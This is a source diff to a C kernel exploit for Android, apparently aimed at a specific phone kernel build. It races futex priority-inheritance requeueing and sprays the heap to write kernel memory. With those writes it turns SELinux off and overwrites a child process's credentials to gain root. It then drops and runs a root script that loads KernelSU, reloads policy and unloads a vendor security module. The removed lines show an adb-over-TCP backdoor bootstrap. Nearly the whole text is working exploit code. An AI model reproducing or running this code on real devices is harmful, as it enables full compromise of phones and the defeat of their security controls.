@@ -11,8 +11,6 @@
 #include <sys/mman.h>
 #include <linux/perf_event.h>
 #include <sys/socket.h>
-#include <netinet/in.h>
-#include <arpa/inet.h>
 #include <sys/utsname.h>
 
 const struct kernel_offsets *active_offsets = NULL;
@@ -83,6 +81,13 @@ static int select_offsets(void) {
   struct utsname uts;
   if (uname(&uts) < 0) return -1;
   pr_info("kernel: %s\n", uts.release);
+#ifdef TARGET_KERNEL_RELEASE
+  if (strcmp(uts.release, TARGET_KERNEL_RELEASE) != 0) {
+    pr_error("PHK110 build requires kernel %s, got %s\n",
+             TARGET_KERNEL_RELEASE, uts.release);
+    return -1;
+  }
+#endif
   for (int i = 0; known_offsets[i].uname_r; i++) {
     if (strcmp(uts.release, known_offsets[i].uname_r) == 0) {
       active_offsets = &known_offsets[i];
@@ -115,7 +120,6 @@ static double timer_ms(void) {
 
 extern int pselect_custom_write;
 extern uintptr_t pselect_custom_target;
-extern uintptr_t pselect_custom_value;
 extern int pselect_child_node;
 void set_pselect_write_mode(uintptr_t target, uintptr_t value, int mode);
 void clear_pselect_write(void);
@@ -127,12 +131,14 @@ atomic_int waiter_ready;
 atomic_int waiter_waiting;
 atomic_int owner_started;
 atomic_int owner_chain_done;
+atomic_int owner_stop;
 atomic_int route_done;
 atomic_int waiter_tid;
 atomic_int punch_consume_go;
 atomic_int punch_consume_stop;
 atomic_int consumer_calls;
 atomic_int consumer_success;
+atomic_int consumer_inflight;
 atomic_int main_route_delay_usec;
 atomic_int pipe_prepare_request;
 atomic_int pipe_prepare_done;
@@ -190,6 +196,7 @@ void *consumer_thread(void *arg __attribute__((unused))) {
         if (atomic_load(&punch_consume_stop) ||
             atomic_load(&punch_consume_go) != seq) break;
         atomic_fetch_add(&consumer_calls, 1);
+        atomic_store(&consumer_inflight, 1);
         errno = 0;
         long sched_ret = sched_setattr_tid(tid, PSELECT_CONSUMER_NICE);
         if (sched_ret != 0) {
@@ -201,6 +208,7 @@ void *consumer_thread(void *arg __attribute__((unused))) {
           }
         }
         if (sched_ret == 0) atomic_fetch_add(&consumer_success, 1);
+        atomic_store(&consumer_inflight, 0);
         calls_this_seq++;
         if (calls_this_seq >= CONSUMER_MAX_CALLS) {
           atomic_store(&punch_consume_go, 0);
@@ -216,15 +224,17 @@ void reset_main_route_state(void) {
   f_wait = 0; f_pi_target = 0; f_pi_chain = 0;
   atomic_store(&waiter_ready, 0); atomic_store(&waiter_waiting, 0);
   atomic_store(&owner_started, 0); atomic_store(&owner_chain_done, 0);
+  atomic_store(&owner_stop, 0);
   atomic_store(&route_done, 0); atomic_store(&waiter_tid, 0);
   atomic_store(&punch_consume_go, 0); atomic_store(&punch_consume_stop, 0);
   atomic_store(&consumer_calls, 0); atomic_store(&consumer_success, 0);
+  atomic_store(&consumer_inflight, 0);
   atomic_store(&main_route_delay_usec, PSELECT_ENTER_DELAY_USEC);
   atomic_store(&pipe_prepare_request, 0); atomic_store(&pipe_prepare_done, 0);
   cfi_last_step = 0; cfi_last_errno = 0;
 }
 
-void run_main_route_threads(void) {
+int run_main_route_threads(void) {
   reset_main_route_state();
   pthread_t waiter, owner, consumer;
   SYSCHK(pthread_create(&waiter, NULL, waiter_thread, NULL));
@@ -236,6 +246,9 @@ void run_main_route_threads(void) {
   errno = 0;
   futex_op(&f_wait, FUTEX_CMP_REQUEUE_PI, 1, (void *)1, &f_pi_target, 0);
   while (!atomic_load(&route_done)) usleep(5000);
+
+  return atomic_load(&consumer_calls) > 0 &&
+         atomic_load(&consumer_success) > 0 && cfi_last_step == 0;
 }
 
 static int do_one_write(uintptr_t target, const char *desc, int mode) {
@@ -246,10 +259,13 @@ static int do_one_write(uintptr_t target, const char *desc, int mode) {
   page_base = prepare_good_kernel_page(PAGE_PAYLOAD_FOPS);
   if (!page_base) { pr_error("  heap spray failed\n"); clear_pselect_write(); return 0; }
   TIMER("  heap spray done");
-  run_main_route_threads();
+  int routed = run_main_route_threads();
   TIMER("  PI route done");
   clear_pselect_write();
-  return 1;
+  if (!routed) {
+    pr_warning("  PI route did not produce a verified write\n");
+  }
+  return routed;
 }
 
 static int check_selinux_off(void) {
@@ -288,45 +304,28 @@ static void write_root_script(void) {
   if (sfd < 0) return;
   const char *script =
     "#!/system/bin/sh\n"
-    "echo '[+] root shell pid='$$ 'uid='$(id -u)\n"
-    "KSUD=$(find /data/app -path '*/com.resukisu.resukisu*/lib/arm64/libksud.so' 2>/dev/null | head -1)\n"
-    "if [ -z \"$KSUD\" ]; then KSUD=/data/adb/ksu/bin/ksud; fi\n"
-    "if grep -q kernelsu /proc/modules 2>/dev/null; then\n"
-    "  echo '[+] KernelSU already loaded'\n"
-    "elif [ -x \"$KSUD\" ] || [ -f \"$KSUD\" ]; then\n"
-    "  echo '[*] ksud:' $KSUD\n"
+    "KSUD=$(find /data/app -path '*/me.weishu.kernelsu*/lib/arm64/libksud.so' 2>/dev/null | head -1)\n"
+    "if [ -z \"$KSUD\" ]; then KSUD=/data/local/tmp/ksud; fi\n"
+    "if [ ! -x \"$KSUD\" ]; then KSUD=/data/adb/ksu/bin/ksud; fi\n"
+    "if ! grep -q kernelsu /proc/modules 2>/dev/null && [ -x \"$KSUD\" ]; then\n"
     "  chmod 755 \"$KSUD\" 2>/dev/null\n"
-    "  KVER=$(uname -r | cut -d. -f1-2)\n"
-    "  AVER=$(uname -r | grep -o 'android[0-9]*')\n"
-    "  KMI=\"${AVER}-${KVER}\"\n"
-    "  echo '[*] KMI=' $KMI\n"
-    "  mkdir -p /data/adb/ksu 2>/dev/null\n"
-    "  echo '[*] ksud late-load --kmi' $KMI\n"
-    "  setsid \"$KSUD\" late-load --kmi \"$KMI\" </dev/null >/dev/null 2>&1 &\n"
-    "  KSUD_PID=$!\n"
-    "  echo '[*] ksud pid='$KSUD_PID\n"
-    "  for w in $(seq 1 30); do\n"
-    "    grep -q kernelsu /proc/modules 2>/dev/null && break\n"
-    "    sleep 1\n"
-    "  done\n"
-    "  grep -q kernelsu /proc/modules 2>/dev/null && echo '[+] KSU LOADED' || echo '[!] KSU NOT loaded'\n"
-    "  grep kernelsu /proc/modules && echo '[+] KSU loaded' || echo '[!] KSU NOT loaded'\n"
+    "  KVER=$(uname -r | cut -d. -f1-2); AVER=$(uname -r | grep -o 'android[0-9]*'); KMI=\"${AVER}-${KVER}\"\n"
+    "  setsid \"$KSUD\" late-load --kmi \"$KMI\" --allow-shell </dev/null >/dev/null 2>&1 &\n"
+    "  for w in $(seq 1 30); do grep -q kernelsu /proc/modules 2>/dev/null && break; sleep 1; done\n"
     "fi\n"
-    "RSPROP=$(find /data/app -path '*/com.resukisu.resukisu*/lib/arm64/libksud.so' 2>/dev/null | head -1)\n"
-    "if [ -n \"$RSPROP\" ]; then\n"
-    "  chmod 755 \"$RSPROP\" 2>/dev/null\n"
-    "  \"$RSPROP\" resetprop -p persist.adb.tcp.port 5555 2>&1 && echo '[+] persist.adb.tcp.port=5555 set via resetprop'\n"
-    "  \"$RSPROP\" resetprop service.adb.tcp.port 5555 2>/dev/null\n"
+    "if load_policy /sys/fs/selinux/policy 2>/dev/null; then\n"
+    "  echo '[*] SELinux policy reloaded'\n"
+    "else\n"
+    "  echo '[!] SELinux policy reload failed'\n"
     "fi\n"
-    "rm -f /data/local/tmp/.ghostlock_w1\n"
-    "APK=$(pm path com.resukisu.resukisu 2>/dev/null | sed 's/package://')\n"
-    "if [ -n \"$APK\" ] && [ -x /data/adb/ksud ]; then\n"
-    "  /data/adb/ksud kernel dynamic-manager set-apk \"$APK\" 2>/dev/null && echo '[+] dynamic manager set'\n"
+    "if su -c 'rmmod oplus_secure_guard_new' >/dev/null 2>&1; then\n"
+    "  echo '[*] removed oplus_secure_guard_new'\n"
+    "else\n"
+    "  echo '[!] oplus_secure_guard_new was absent or rmmod failed'\n"
     "fi\n"
     "echo 1 > /sys/fs/selinux/enforce 2>/dev/null\n"
-    "echo '[*]' $(id) 'enforce='$(cat /sys/fs/selinux/enforce 2>/dev/null)\n"
-    "echo '[+] done'\n"
-    "if [ -t 0 ]; then exec /system/bin/sh -i; fi\n";
+    "echo '[!] Reconnect Wi-Fi or mobile data if network is unavailable'\n"
+    "rm -f /data/local/tmp/.ghostlock_w1\n";
   write(sfd, script, strlen(script));
   close(sfd);
 }
@@ -403,19 +402,17 @@ static void child_main(struct child_pipes *p) {
   char cmd;
   while (read(p->cmd_r, &cmd, 1) == 1) {
     if (cmd == 'C') { uint32_t uid = getuid(); write(p->uid_w, &uid, sizeof(uid)); }
-    else if (cmd == 'G') break;
+    else if (cmd == 'G' || cmd == 'X') break;
   }
   close(p->cmd_r); close(p->uid_w);
   if (getuid() != 0) _exit(1);
-  pid_t gc = fork();
-  if (gc == 0) {
-    int efd = open("/sys/fs/selinux/enforce", O_WRONLY);
-    if (efd >= 0) { write(efd, "0", 1); close(efd); }
+  pid_t worker = fork();
+  if (worker == 0) {
     execl("/system/bin/sh", "sh", "/data/local/tmp/.ghostlock_root.sh", NULL);
     _exit(1);
   }
-  if (gc > 0) waitpid(gc, NULL, 0);
-  for (;;) pause();
+  if (worker > 0) waitpid(worker, NULL, 0);
+  _exit(0);
 }
 
 static pid_t spawn_child(struct child_pipes *p) {
@@ -436,6 +433,7 @@ int run_exploit(int argc, char **argv) {
   disable_rseq_for_thread();
   set_unbuffer();
   set_limit();
+  write_root_script();
 
   if (!active_offsets && select_offsets() < 0) return 1;
 
@@ -451,23 +449,21 @@ int run_exploit(int argc, char **argv) {
   timer_reset();
   TIMER("exploit start");
 
-  write_root_script();
-
-  /* Phase 1: Disable SELinux */
+  /* PHK110 needs W1 while enforcing: perf_event_open is denied until the
+   * SELinux state is permissive. */
+  /* Phase 1: Disable SELinux before task discovery. */
   int selinux_ok = check_selinux_off();
   if (!selinux_ok) {
     slab_drain();
     TIMER("pre-W1 drain");
-    for (int att = 1; att <= 5 && !selinux_ok; att++) {
-      pr_info("Write 1 attempt %d/5\n", att);
-      do_one_write(data_addr(SELINUX_ENFORCING), "W1: SELinux", 1);
-      usleep(100000);
-      if (check_selinux_off()) { pr_success("SELinux DISABLED\n"); selinux_ok = 1; }
-    }
+    pr_info("Write 1: SELinux\n");
+    do_one_write(data_addr(SELINUX_ENFORCING), "W1: SELinux", 1);
+    usleep(100000);
+    if (check_selinux_off()) { pr_success("SELinux permissive\n"); selinux_ok = 1; }
     if (!selinux_ok) { pr_error("Write 1 failed\n"); return 1; }
     TIMER("Write 1 complete");
   } else {
-    pr_success("SELinux already off\n");
+    pr_success("SELinux already permissive\n");
   }
 
   /* Phase 2: Find child task_struct + cred overwrite */
@@ -501,92 +497,52 @@ int run_exploit(int argc, char **argv) {
   }
 
   pr_info("child_pid=%d child_task=0x%016zx\n", child, child_task);
+  pr_info("DEBUG: INIT_CRED=0x%016llx data_addr=0x%016llx\n",
+          (unsigned long long)INIT_CRED,
+          (unsigned long long)data_addr(INIT_CRED));
+  pr_info("DEBUG: cred_off=0x%x\n", TASK_CRED_OFF);
   pselect_child_node = 1;
 
-  int got_root = 0;
-  for (int round = 1; round <= 10 && !got_root; round++) {
-    pr_info("round %d/10: cred write\n", round);
-    slab_drain();
-    do_one_write(child_task + TASK_CRED_OFF, "W2: cred", 2);
-    usleep(50000);
-    write(pipes.cmd_w, "C", 1);
-    uint32_t child_uid = 9999;
-    read(pipes.uid_r, &child_uid, sizeof(child_uid));
-    pr_info("child uid = %u\n", child_uid);
-    if (child_uid == 0) { pr_success("child is root!\n"); got_root = 1; }
+  pr_info("Write 2: cred\n");
+  int cred_ok = do_one_write(child_task + TASK_CRED_OFF, "W2: cred", 2);
+  if (!cred_ok) {
+    pr_warning("W2 write route failed; checking child\n");
   }
-
-  write(pipes.cmd_w, "G", 1);
-  close(pipes.cmd_w); close(pipes.uid_r);
-
-  if (!got_root) {
-    pr_error("failed after 10 rounds\n");
+  usleep(50000);
+  write(pipes.cmd_w, "C", 1);
+  uint32_t child_uid = 9999;
+  read(pipes.uid_r, &child_uid, sizeof(child_uid));
+  pr_info("child uid = %u\n", child_uid);
+  if (child_uid != 0) {
+    write(pipes.cmd_w, "X", 1);
+    close(pipes.cmd_w); close(pipes.uid_r);
+    pr_error("W2 failed to produce root\n");
     waitpid(child, NULL, 0);
     return 1;
   }
+  pr_success("child is root!\n");
 
   sleep(2);
   TIMER("exploit complete");
-
-  /* Wait for KSU su to become available, then fix SELinux policycap */
-  pr_info("waiting for su...\n");
-  for (int i = 0; i < 60; i++) {
-    if (system("su -c 'id' > /dev/null 2>&1") == 0) {
-      pr_success("su ready, fixing SELinux policy\n");
-      system("su -c 'load_policy /sys/fs/selinux/policy' > /dev/null 2>&1");
-      pr_success("load_policy done\n");
-      break;
-    }
-    sleep(1);
+  write(pipes.cmd_w, "G", 1);
+  close(pipes.cmd_w); close(pipes.uid_r);
+  waitpid(child, NULL, 0);
+  int enforce_fd = open("/sys/fs/selinux/enforce", O_RDONLY | O_CLOEXEC);
+  char enforce_state = '?';
+  if (enforce_fd >= 0) {
+    if (read(enforce_fd, &enforce_state, 1) != 1) enforce_state = '?';
+    close(enforce_fd);
   }
-
+  if (enforce_state == '1')
+    pr_success("KernelSU ready; SELinux enforcing restored\n");
+  else if (enforce_state == '0')
+    pr_warning("KernelSU ready; SELinux remains permissive\n");
+  else
+    pr_warning("KernelSU ready; SELinux state could not be read\n");
   return 0;
 }
 
 int install_embedded_wallpaper(void) { return 0; }
-
-static int run_write1_only(void);
-extern int mini_adb_shell(const char *cmd);
-
-/* --bootstrap mode: runs from app context (any UID, with seccomp).
- * 1) Write 1 → SELinux off
- * 2) setprop to enable adb TCP on 5555 (SELinux off → property_service allows it)
- * 3) mini-adb connects to 127.0.0.1:5555, authenticates with pre-pushed key,
- *    runs full exploit via adb shell (no app seccomp → perf works)
- */
-static int run_bootstrap(void) {
-  log_startup_context();
-
-  int ret = run_write1_only();
-  if (ret != 0) return ret;
-
-  /* Wait for adb TCP on port 5555 */
-  pr_info("Waiting for adb TCP on port 5555...\n");
-  for (int i = 0; i < 30; i++) {
-    int sock = socket(AF_INET, SOCK_STREAM, 0);
-    struct sockaddr_in addr = {
-      .sin_family = AF_INET,
-      .sin_port = htons(5555),
-      .sin_addr.s_addr = htonl(0x7f000001)
-    };
-    int c = (sock >= 0) ? connect(sock, (struct sockaddr *)&addr, sizeof(addr)) : -1;
-    if (sock >= 0) close(sock);
-    if (c == 0) {
-      pr_success("adbd ready on port 5555 (attempt %d)\n", i + 1);
-      goto tcp_ready;
-    }
-    usleep(1000000);
-  }
-  pr_error("adbd not on TCP 5555 after 30s\n");
-  return 1;
-tcp_ready:
-  usleep(200000);
-  pr_info("Connecting via mini-adb...\n");
-  int adb_ret = mini_adb_shell("/data/local/tmp/a/e");
-  pr_info("mini-adb returned %d\n", adb_ret);
-
-  return adb_ret;
-}
 
 static int run_write1_only(void) {
   disable_rseq_for_thread();
@@ -601,7 +557,7 @@ static int run_write1_only(void) {
   kaslr_done = 1;
 
   if (check_selinux_off()) {
-    pr_success("SELinux already off\n");
+    pr_success("SELinux already permissive\n");
     return 0;
   }
 
@@ -611,7 +567,7 @@ static int run_write1_only(void) {
     do_one_write(data_addr(SELINUX_ENFORCING), "W1: SELinux", 1);
     usleep(100000);
     if (check_selinux_off()) {
-      pr_success("SELinux DISABLED\n");
+      pr_success("SELinux permissive\n");
       return 0;
     }
   }
@@ -620,8 +576,6 @@ static int run_write1_only(void) {
 }
 
 int main(int argc, char **argv) {
-    if (argc > 1 && strcmp(argv[1], "--bootstrap") == 0)
-        return run_bootstrap();
     if (argc > 1 && strcmp(argv[1], "--write1") == 0)
         return run_write1_only();
     return run_exploit(argc, argv);
